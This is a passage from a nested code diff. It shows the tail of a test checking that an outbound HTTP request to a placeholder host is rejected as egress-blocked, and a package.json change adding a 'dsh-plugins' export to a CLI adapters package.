++        request.request("https://source.example/source", { maxBytes: 1024, timeoutMs: 1000 }),
++      ).rejects.toMatchObject({ code: "DSH_HTTP_FAILED", cause: { code: "egress_blocked" } });
++    },
++  );
++});
+diff --git a/apps/zcode-cli/packages/adapters/package.json b/apps/zcode-cli/packages/adapters/package.json
+index 6d4a9558..4bac0bd4 100644
+--- a/apps/zcode-cli/packages/adapters/package.json
++++ b/apps/zcode-cli/packages/adapters/package.json
+@@ -66,6 +66,10 @@
+       "types": "./dist/plugins/index.d.ts",
+       "import": "./dist/plugins/index.js"
+     },
++    "./dsh-plugins": {
++      "types": "./dist/dsh-plugins/index.d.ts",
++      "import": "./dist/dsh-plugins/index.js"
++    },
+     "./auth": {
+       "types": "./dist/auth/index.d.ts",
+       "import": "./dist/auth/index.js"
